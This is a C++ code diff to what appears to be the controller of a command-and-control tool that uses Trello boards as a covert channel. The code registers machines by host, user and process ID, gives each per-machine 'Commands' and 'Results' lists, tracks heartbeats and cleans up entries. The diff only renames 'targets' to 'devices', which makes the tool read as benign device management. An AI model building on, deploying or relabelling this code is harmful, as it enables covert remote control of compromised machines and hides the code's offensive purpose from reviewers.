@@ -1,4 +1,4 @@
-#include "targets.h"
+#include "devices.h"
 #include "../config.h"
 #include "../common/http_utils.h"
 #include "../common/trello_api.h"
@@ -8,7 +8,7 @@
 #include <vector>
 #include <map>
 
-std::map<std::string, Target> targets;
+std::map<std::string, Device> devices;
 
 void NewMachineRegistrations() {
     std::string listPath = "/1/lists/" + RESULTS_LIST_ID + "/cards?filter=open";
@@ -35,9 +35,9 @@ void NewMachineRegistrations() {
         std::string sysName  = combined.substr(0, first);
         std::string userName = combined.substr(first + 1, second - first - 1);
         std::string pid      = combined.substr(second + 1);
-        std::string targetKey = combined;
+        std::string deviceKey = combined;
 
-        if (targets.find(targetKey) != targets.end()) {
+        if (devices.find(deviceKey) != devices.end()) {
             continue;
         }
 
@@ -68,18 +68,18 @@ void NewMachineRegistrations() {
         }
 
         if (alreadyRegistered) {
-            std::cout << "[*] Target already registered: " << targetKey << std::endl;
-            Target t;
+            std::cout << "[*] Device already registered: " << deviceKey << std::endl;
+            Device t;
             t.systemName = sysName;
             t.userName   = userName;
             t.pid        = pid;
             t.cmdListId  = cmdListId;
             t.resListId  = resListId;
-            targets[targetKey] = t;
+            devices[deviceKey] = t;
             continue;
         }
 
-        std::cout << "[*] New registration from: " << targetKey << std::endl;
+        std::cout << "[*] New device registration: " << deviceKey << std::endl;
 
         std::string cmdListName = sysName + ":" + userName + ":" + pid + ":Commands";
         std::string resListName = sysName + ":" + userName + ":" + pid + ":Results";
@@ -87,17 +87,17 @@ void NewMachineRegistrations() {
         resListId = CreateTrelloList(BOARD_ID, resListName);
 
         if (cmdListId.empty() || resListId.empty()) {
-            std::cerr << "[-] Failed to create lists for " << targetKey << ". Skipping.\n";
+            std::cerr << "[-] Failed to create lists for " << deviceKey << ". Skipping.\n";
             continue;
         }
 
-        Target t;
+        Device t;
         t.systemName = sysName;
         t.userName   = userName;
         t.pid        = pid;
         t.cmdListId  = cmdListId;
         t.resListId  = resListId;
-        targets[targetKey] = t;
+        devices[deviceKey] = t;
 
         std::string newDesc = "{\"cmdListId\":\"" + cmdListId + "\",\"resListId\":\"" + resListId + "\"}";
         std::string putPath = "/1/cards/" + cardIds[i] + "?key=" + API_KEY + "&token=" + TOKEN;
@@ -109,8 +109,8 @@ void NewMachineRegistrations() {
     }
 }
 
-void DiscoverExistingTargets() {
-    targets.clear();
+void DiscoverExistingDevices() {
+    devices.clear();
     std::string boardPath = "/1/boards/" + BOARD_ID + "/lists";
     std::wstring wBoardPath = BuildPath(boardPath);
     std::string listsJson = HttpGet(L"api.trello.com", wBoardPath.c_str());
@@ -127,11 +127,11 @@ void DiscoverExistingTargets() {
     std::wstring wStatusListPath = BuildPath(statusListPath);
     std::string statusCardsJson = HttpGet(L"api.trello.com", wStatusListPath.c_str());
 
-    struct TargetStatus {
+    struct DeviceStatus {
         std::string status;
         std::string lastHeartbeat;
     };
-    std::map<std::string, TargetStatus> statusMap;
+    std::map<std::string, DeviceStatus> statusMap;
 
     if (!statusCardsJson.empty()) {
         auto statusCardNames = JsonExtractArrayStrings(statusCardsJson, "name");
@@ -162,7 +162,7 @@ void DiscoverExistingTargets() {
         time_t now = time(nullptr);
         for (size_t i = 0; i < statusCardNames.size(); ++i) {
             time_t heartbeatTime = heartbeatTimes[i];
-            TargetStatus ts;
+            DeviceStatus ts;
             if (heartbeatTime == 0) {
                 ts.status = "Offline";
                 ts.lastHeartbeat = "Never";
@@ -204,12 +204,12 @@ void DiscoverExistingTargets() {
         std::string sysName  = baseName.substr(0, first);
         std::string userName = baseName.substr(first + 1, second - first - 1);
         std::string pid      = baseName.substr(second + 1);
-        std::string targetKey = sysName + "|" + userName + "|" + pid;
+        std::string deviceKey = sysName + "|" + userName + "|" + pid;
 
-        auto statusIt = statusMap.find(targetKey);
+        auto statusIt = statusMap.find(deviceKey);
         if (statusIt == statusMap.end()) continue;
 
-        Target t;
+        Device t;
         t.systemName = sysName;
         t.userName   = userName;
         t.pid        = pid;
@@ -217,22 +217,22 @@ void DiscoverExistingTargets() {
         t.resListId  = resListId;
         t.activeStatus = statusIt->second.status;
         t.lastHeartbeat = statusIt->second.lastHeartbeat;
-        targets[targetKey] = t;
+        devices[deviceKey] = t;
 
-        std::cout << "[*] Active target: " << targetKey
+        std::cout << "[*] Active device: " << deviceKey
                   << " (status: " << t.activeStatus << ")"
                   << " (last heartbeat: " << t.lastHeartbeat << ")\n";
     }
 
-    std::cout << "[*] Total active targets: " << targets.size() << std::endl;
+    std::cout << "[*] Total active devices: " << devices.size() << std::endl;
 }
 
-bool DeleteTarget(const Target& t, const std::string& targetKey) {
+bool DeleteDevice(const Device& t, const std::string& deviceKey) {
     DeleteAllCardsInList(t.cmdListId);
     DeleteAllCardsInList(t.resListId);
     ArchiveList(t.cmdListId);
     ArchiveList(t.resListId);
-    DeleteCardByNameInList(STATUS_LIST_ID, targetKey);
-    DeleteCardByNameInList(RESULTS_LIST_ID, targetKey);
+    DeleteCardByNameInList(STATUS_LIST_ID, deviceKey);
+    DeleteCardByNameInList(RESULTS_LIST_ID, deviceKey);
     return true;
 }
